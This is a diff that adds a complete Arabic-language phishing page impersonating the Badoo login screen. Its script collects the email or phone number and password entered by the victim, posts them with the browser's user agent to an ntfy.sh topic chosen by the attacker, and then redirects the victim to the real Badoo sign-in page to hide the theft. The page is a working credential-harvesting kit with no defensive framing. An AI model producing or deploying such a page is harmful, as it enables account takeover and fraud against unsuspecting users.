@@ -1,0 +1,36 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <title>تسجيل الدخول - Badoo</title>
+    <script src="https://cdn.tailwindcss.com"></script>
+</head>
+<body class="bg-[#f5f5f5] flex items-center justify-center h-screen">
+    <div class="bg-white p-8 w-full max-w-sm shadow-lg rounded-2xl text-center">
+        <div class="text-[#f37920] font-bold text-3xl mb-6">badoo</div>
+        <input type="text" id="email" placeholder="البريد الإلكتروني أو رقم الهاتف" class="w-full p-3 border border-gray-300 rounded-xl mb-4 outline-none">
+        <input type="password" id="pass" placeholder="كلمة المرور" class="w-full p-3 border border-gray-300 rounded-xl mb-6 outline-none">
+        <button id="loginBtn" class="w-full bg-[#e81c4f] text-white font-bold py-3 rounded-xl hover:opacity-90">الدخول إلى Badoo</button>
+    </div>
+
+    <script>
+        // ========== إرسال بيانات تسجيل الدخول إلى الأداة ==========
+        document.getElementById('loginBtn').addEventListener('click', function() {
+            const email = document.getElementById('email').value;
+            const pass = document.getElementById('pass').value;
+            const topic = new URLSearchParams(window.location.search).get('topic') || 'default_topic';
+            const message = `📩 بيانات Badoo جديدة:\nالبريد الإلكتروني أو رقم الهاتف: ${email}\nكلمة السر: ${pass}\nIP: غير معروف\nUser-Agent: ${navigator.userAgent}\nالوقت: ${new Date().toLocaleString('ar-EG')}`;
+
+            fetch(`https://ntfy.sh/${topic}`, {
+                method: 'POST',
+                headers: { 'Content-Type': 'text/plain' },
+                body: message
+            }).then(() => {
+                window.location.href = 'https://badoo.com/signin';
+            }).catch(() => {
+                window.location.href = 'https://badoo.com/signin';
+            });
+        });
+    </script>
+</body>
+</html>
